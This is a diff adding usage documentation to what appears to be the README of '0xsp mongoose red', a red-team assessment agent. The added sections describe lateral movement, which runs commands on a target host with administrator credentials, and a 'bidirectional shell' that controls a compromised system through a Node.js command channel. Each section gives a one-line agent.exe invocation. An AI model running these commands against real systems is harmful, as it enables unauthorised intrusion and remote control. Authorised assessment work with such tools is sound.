@@ -33,6 +33,22 @@ also, you can port any results into node js application via the following comman
 ```
 agent.exe -e -o nodejsip -x password 
 ```
+### lateral movements 
+
+lateral movement is one of the required strategies while doing an assessment, by the agent you will be able to start this attack and execute a desired commands on the system by specifying the address of node js bidirectional communication channel API. for an example if you wanna execute a new process on the targeted system you are attacking, you have to navigate into NodeJs application and choose or type the command you would you like to pass.   
+
+```
+agent.exe -lr -host 192.168.14.1 -username administrator -password blabla -srvhost nodejsip
+
+```
+
+### bidirectional shell 
+
+a feature of 0xsp mongoose red means for sending commands to and receiving output from a compromised system over the Web service channel.
+
+```
+agent.exe -cmd -srvhost nodejsip -x password 
+```
 
 
 
